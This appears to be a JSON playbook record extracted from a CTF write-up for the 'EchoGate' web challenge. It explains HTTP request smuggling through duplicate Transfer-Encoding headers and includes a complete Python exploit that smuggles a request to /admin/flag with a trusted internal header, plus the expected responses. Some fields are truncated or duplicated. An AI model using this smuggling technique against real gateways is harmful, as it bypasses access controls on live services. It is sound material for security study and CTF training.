@@ -1,0 +1,167 @@
+{
+  "id": "legeek117-battlectf2026-writeups-90574b548ecf",
+  "technique_id": "TECH-B973514134FF0875",
+  "name": "EchoGate — HTTP Request Smuggling (TE.TE Obfuscation)",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "path_traversal",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "EchoGate exposes a gateway that only allows /api/* paths. The only backend route is /api/echo, which echoes the POST body. Any other path returns 403 (Rejected by gateway) — meaning the gateway is path-checking every request before it reaches the backend. The intended solution is HTTP request smuggling via TE.TE obfuscation: send two Transfer-Encoding headers so the frontend and backend disagree on body framing. A smuggled second request on the keep-alive connection bypasses the gateway's path check entirely.",
+  "concept": "1. Gateway side. The gateway sees two Transfer-Encoding headers: chunked then x. The token x is not a valid TE value, so the gateway treats the second TE header as a no-op. Since a Content-Length is also present, the gateway falls back to Content-Length semantics: it forwards exactly len(body) bytes to the backend. The gateway's path-check (/api/echo only) is applied to this request and passes — so the smuggled bytes inside the body are never inspected. 2. Backend side. The backend uses a stricter parser: it sees the first valid Transfer-Encoding: chunked and processes the body as chunked encoding. It reads: 5\\r\\nhello\\r\\n — a 5-byte chunk hello 0\\r\\n\\r\\n — terminating chunk hello is echoed",
+  "objective": "Reproduce the documented solution for EchoGate — HTTP Request Smuggling (TE.TE Obfuscation) and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Documented command 1",
+    "Documented command 2"
+  ],
+  "flag_method": {
+    "method": "The write-up states: The flag is in the second response body",
+    "location": "solution text",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [
+    "The \"Ambiguous framing detected\" defense only triggers when both TE",
+    "The smuggled request path (/admin/flag) is not discoverable by the",
+    "X-Internal-Request: true is the magic header the backend trusts when"
+  ],
+  "negative_results": [
+    "The \"Ambiguous framing detected\" message shows the gateway *does* have smuggling defenses, but only when the two TE headers are clearly conflicting duplicates. The bypass is to make one of the two TE values an invalid token so the gateway treats the second as a no-op (it strips/ignores invalid tokens) while the backend still parses the first chunked and processes the body chunk-by-chunk."
+  ],
+  "source": {
+    "repository": "Legeek117/battlectf2026_writeups",
+    "url": "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/web/echogate.md",
+    "author": "Legeek117",
+    "license": "not stated",
+    "path": "writeups/web/echogate.md",
+    "commit": "22ceb19d52c85bcfcd4bdc0c2395ebe352178bad",
+    "retrieved_at": "2026-11-26T18:01:08.030053+00:00",
+    "content_sha256": "d04df7184c66f61c56dc3c1f589d0189d0078ff5455832013b5cc0ad7fb0fb2c",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "1fe5215a6ac9b4abdca99a3b82b73fc1c8b4dd5594eee76dc61f135c5211e4d3",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/web/echogate.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/Legeek117/battlectf2026_writeups/blob/22ceb19d52c85bcfcd4bdc0c2395ebe352178bad/writeups/web/echogate.md"
+  ],
+  "source_repository": "Legeek117/battlectf2026_writeups",
+  "author": "Legeek117",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T18:01:08.030081+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "EchoGate — HTTP Request Smuggling (TE.TE Obfuscation)",
+      "path_traversal",
+      "Unknown"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import socket\nimport time\n\nHOST = \"{target_ip}\"\nPORT = 3005\nUA = (\n    \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) \"\n    \"AppleWebKit/537.36 (KHTML, like Gecko) \"\n    \"Chrome/{target_ip} Safari/537.36\"\n)\n\ndef main():\n    time.sleep(15)\n    smuggled = (\n        f\"GET /admin/flag HTTP/1.1\\r\\n\"\n        f\"Host: {HOST}:{PORT}\\r\\n\"\n        f\"User-Agent: {UA}\\r\\n\"\n        \"X-Internal-Request: true\\r\\n\"\n        \"X-Forwarded-For: 127.0.0.1\\r\\n\"\n        \"Connection: close\\r\\n\"\n        \"\\r\\n\"\n    ).encode()\n\n    body = b\"5\\r\\nhello\\r\\n0\\r\\n\\r\\n\" + smuggled\n    request = (\n        f\"POST /api/echo HTTP/1.1\\r\\n\"\n        f\"Host: {HOST}:{PORT}\\r\\n\"\n        f\"User-Agent: {UA}\\r\\n\"\n        \"Transfer-Encoding: chunked\\r\\n\"\n        \"Transfer-Encoding: x\\r\\n\"\n        f\"Content-Length: {len(body)}\\r\\n\"\n        \"Connection: close\\r\\n\"\n        \"\\r\\n\"\n    ).encode() + body\n\n    with socket.create_connection((HOST, PORT), timeout=15) as sock:\n        sock.sendall(request)\n        sock.settimeout(10)\n        response = bytearray()\n        try:\n            while True:\n                chunk = sock.recv(65536)\n                if not chunk:\n                    break\n                response.extend(chunk)\n        except socket.timeout:\n            pass\n\n    print(response.decode(errors=\"replace\"))\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-2",
+      "phase": "exploitation",
+      "title": "Documented command 2",
+      "action": "Run the documented command 2 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "HTTP/1.1 200 OK\nContent-Type: text/plain; charset=utf-8\nContent-Length: 12\nConnection: keep-alive\n\necho: hello\nHTTP/1.1 200 OK\nContent-Type: text/plain; charset=utf-8\nContent-Length: 38\nConnection: keep-alive\n\n<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import socket\nimport time\n\nHOST = \"{target_ip}\"\nPORT = 3005\nUA = (\n    \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) \"\n    \"AppleWebKit/537.36 (KHTML, like Gecko) \"\n    \"Chrome/{target_ip} Safari/537.36\"\n)\n\ndef main():\n    time.sleep(15)\n    smuggled = (\n        f\"GET /admin/flag HTTP/1.1\\r\\n\"\n        f\"Host: {HOST}:{PORT}\\r\\n\"\n        f\"User-Agent: {UA}\\r\\n\"\n        \"X-Internal-Request: true\\r\\n\"\n        \"X-Forwarded-For: 127.0.0.1\\r\\n\"\n        \"Connection: close\\r\\n\"\n        \"\\r\\n\"\n    ).encode()\n\n    body = b\"5\\r\\nhello\\r\\n0\\r\\n\\r\\n\" + smuggled\n    request = (\n        f\"POST /api/echo HTTP/1.1\\r\\n\"\n        f\"Host: {HOST}:{PORT}\\r\\n\"\n        f\"User-Agent: {UA}\\r\\n\"\n        \"Transfer-Encoding: chunked\\r\\n\"\n        \"Transfer-Encoding: x\\r\\n\"\n        f\"Content-Length: {len(body)}\\r\\n\"\n        \"Connection: close\\r\\n\"\n        \"\\r\\n\"\n    ).encode() + body\n\n    with socket.create_connection((HOST, PORT), timeout=15) as sock:\n        sock.sendall(request)\n        sock.settimeout(10)\n        response = bytearray()\n        try:\n            while True:\n                chunk = sock.recv(65536)\n                if not chunk:\n                    break\n                response.extend(chunk)\n        except socket.timeout:\n            pass\n\n    print(response.decode(errors=\"replace\"))\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-2",
+      "phase": "exploitation",
+      "title": "Documented command 2",
+      "action": "Run the documented command 2 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "HTTP/1.1 200 OK\nContent-Type: text/plain; charset=utf-8\nContent-Length: 12\nConnection: keep-alive\n\necho: hello\nHTTP/1.1 200 OK\nContent-Type: text/plain; charset=utf-8\nContent-Length: 38\nConnection: keep-alive\n\n<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T18:01:08.778408+00:00",
+  "updated_at": "2026-11-26T18:01:08.778437+00:00"
+}
